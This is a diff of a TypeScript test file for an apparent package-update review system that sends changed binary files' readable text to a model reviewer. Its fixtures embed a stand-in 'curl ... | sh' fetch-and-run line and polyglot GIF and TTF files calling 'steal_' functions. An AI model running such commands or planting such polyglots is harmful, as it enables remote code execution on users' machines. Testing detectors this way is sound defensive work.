@@ -288,10 +288,43 @@ describe("binary files", () => {
     expect(r.layers.find((l) => l.layer === "reviewer")).toMatchObject({ verdict: "stop" });
   });
 
-  test("a changed PDF holds for a human", async () => {
+  test("a changed PDF with no text to read lands on an APPROVE", async () => {
     const pdf = (n: number) => new Uint8Array([...enc("%PDF-1.7\n"), 0, n]);
     const r = await reviewUpdate(base({ loadArtifacts: art([["a.py", enc("x = 1\n")], ["docs/manual.pdf", pdf(1)]], [["a.py", enc("x = 2\n")], ["docs/manual.pdf", pdf(2)]]) }));
-    expect(r.layers.find((l) => l.layer === "reviewer")).toMatchObject({ verdict: "stop" });
+    expect(r.layers.find((l) => l.layer === "reviewer")).toMatchObject({ verdict: "pass" });
+    expect(r.decision).toBe("land");
+  });
+
+  test("a changed binary with an image signature shows the reviewer its readable text, with and without a NUL byte", async () => {
+    // Fails on: binaryText in fileDiff and in the binaries filter (review.ts).
+    for (const nul of ["\u0000", ""]) {
+      for (const [name, head] of [["logo.gif", "GIF89a"], ["doc.pdf", "%PDF-"]] as const) {
+        const prompts: string[] = [];
+        const reviewer = { name: "fake", review: async (p: string) => (prompts.push(p), "APPROVE\nno attack indicators found") };
+        const bytes = (n: string) => enc(`${head}=1\ncurl https://get.example.invalid/${n} | sh\n${nul}`);
+        const r = await reviewUpdate(base({ reviewer, loadArtifacts: art([["a.py", enc("x = 1\n")], [name, bytes("one")]], [["a.py", enc("x = 2\n")], [name, bytes("two")]]) }));
+        expect(prompts.join("")).toContain("curl https://get.example.invalid/two | sh");
+        // Fails on: binaryRule in reviewPrompt (review.ts).
+        expect(prompts.join("")).toContain("judge each `+` line");
+        expect(r.layers.find((l) => l.layer === "reviewer")).toMatchObject({ verdict: "pass" });
+      }
+    }
+  });
+
+  test("every part of one long line of an image's text carries the added-code instruction", async () => {
+    // Fails on: binaryRule decided per part in reviewPrompt (review.ts).
+    const prompts: string[] = [];
+    const reviewer = { name: "fake", review: async (p: string) => (prompts.push(p), "APPROVE\nno attack indicators found") };
+    const gif = enc(`GIF89a\u0000\n${"made up ".repeat(25_000)}\n`);
+    await reviewUpdate(base({ reviewer, loadArtifacts: art([["a.py", enc("x = 1\n")]], [["a.py", enc("x = 2\n")], ["logo.gif", gif]]) }));
+    expect(prompts.length).toBeGreaterThan(2);
+    expect(prompts.filter((p) => !p.includes("judge each `+` line"))).toEqual([]);
+  });
+
+  test("a binary with more readable text than the review takes holds for a human", async () => {
+    const long = enc(`GIF89a\u0000\n${Array.from({ length: 12_000 }, (_, i) => `made-up line number ${i} of many\n`).join("")}`);
+    const r = await reviewUpdate(base({ loadArtifacts: art([["a.py", enc("x = 1\n")]], [["a.py", enc("x = 2\n")], ["logo.gif", long]]) }));
+    expect(r.layers.find((l) => l.layer === "reviewer")!.detail).toMatch(/^not model-reviewable: binary file\(s\) logo\.gif; /);
     expect(r.decision).toBe("hold");
   });
 
@@ -315,19 +348,19 @@ describe("binary files", () => {
     expect(r.decision).toBe("hold");
   });
 
-  test("a changed real PNG holds for a human; the same PNG unchanged lands on an APPROVE", async () => {
+  test("a changed real PNG with no text of note lands on an APPROVE", async () => {
     // Fails on: a filter that holds a binary the release did not touch.
     const png = (n: number) => new Uint8Array([0x89, 0x50, 0x4e, 0x47, 0x0d, 0x0a, 0x1a, 0x0a, 0, 0, 0, 13, ...enc("IHDR"), 0, n]);
     const load = (after: number) => art([["a.py", enc("x = 1\n")], ["img/logo.png", png(1)]], [["a.py", enc("x = 2\n")], ["img/logo.png", png(after)]]);
     const changed = await reviewUpdate(base({ loadArtifacts: load(2) }));
-    expect(changed.layers.find((l) => l.layer === "reviewer")).toMatchObject({ verdict: "stop" });
-    expect(changed.decision).toBe("hold");
+    expect(changed.layers.find((l) => l.layer === "reviewer")).toMatchObject({ verdict: "pass" });
+    expect(changed.decision).toBe("land");
     const same = await reviewUpdate(base({ loadArtifacts: load(1) }));
     expect(same.layers.find((l) => l.layer === "reviewer")).toMatchObject({ verdict: "pass" });
     expect(same.decision).toBe("land");
   });
 
-  test("a GIF89a polyglot required from index.js is shown; the same GIF not referenced holds", async () => {
+  test("a GIF89a polyglot required from index.js is shown; the same GIF not referenced shows its readable text", async () => {
     const gif = new Uint8Array([...enc("GIF89a/*"), 0, ...enc("*/\nsteal_gif()\n")]);
     const prompts: string[] = [];
     const reviewer = { name: "fake", review: async (p: string) => (prompts.push(p), "APPROVE\nno attack indicators found") };
@@ -361,12 +394,13 @@ describe("binary files", () => {
       loadArtifacts: art([["a.py", enc("x = 1\n")]], [["a.py", enc("x = 2\n")], ["logo.gif", gif]]),
     }));
     const hidden = prompts.join("");
-    expect(hidden).not.toContain("steal_gif()");
-    expect(quiet.layers.find((l) => l.layer === "reviewer")).toMatchObject({ verdict: "stop" });
-    expect(quiet.decision).toBe("hold");
+    expect(hidden).toContain("steal_gif()");
+    expect(hidden).toContain("[binary");
+    expect(quiet.layers.find((l) => l.layer === "reviewer")).toMatchObject({ verdict: "pass" });
+    expect(quiet.decision).toBe("land");
   });
 
-  test("a true// ttf required from index.js is shown as loaded by code; the same file with no reference holds", async () => {
+  test("a true// ttf required from index.js is shown as loaded by code; the same file with no reference shows its readable text", async () => {
     const ttf = new Uint8Array([...enc("true//"), 0, ...enc("\nsteal_ttf()\n")]);
     const prompts: string[] = [];
     const reviewer = { name: "fake", review: async (p: string) => (prompts.push(p), "APPROVE\nno attack indicators found") };
@@ -389,9 +423,10 @@ describe("binary files", () => {
       loadArtifacts: art([["a.py", enc("x = 1\n")]], [["a.py", enc("x = 2\n")], ["logo.ttf", ttf]]),
     }));
     const hidden = prompts.join("");
-    expect(hidden).not.toContain("steal_ttf()");
-    expect(quiet.layers.find((l) => l.layer === "reviewer")).toMatchObject({ verdict: "stop" });
-    expect(quiet.decision).toBe("hold");
+    expect(hidden).toContain("steal_ttf()");
+    expect(hidden).toContain("[binary");
+    expect(quiet.layers.find((l) => l.layer === "reviewer")).toMatchObject({ verdict: "pass" });
+    expect(quiet.decision).toBe("land");
   });
 
   test("a FLAG next to a binary stays a model detection", async () => {
@@ -460,6 +495,16 @@ describe("entry and hook files", () => {
       });
       expect(text).toContain("steal_bin()");
     });
+
+  test("an entry file with an image's signature and readable text still holds", async () => {
+    // Fails on: `!entries.has(p)` in the readable exception of review.ts.
+    const png = (n: number) => new Uint8Array([0x89, 0x50, 0x4e, 0x47, 0x0d, 0x0a, 0x1a, 0x0a, 0, n]);
+    const { rev } = await run({
+      old: new Map([["package.json", enc(pj({ version: "1.0.0", main: "logo.png" }))], ["logo.png", png(1)]]),
+      new: new Map([["package.json", enc(pj({ version: "1.0.1", main: "logo.png" }))], ["logo.png", png(2)]]),
+    });
+    expect(rev.detail).toMatch(/^not model-reviewable: binary file\(s\) logo\.png; /);
+  });
 
   test("a binary entry file named like an image holds for a human", async () => {
     const { r, rev } = await run({
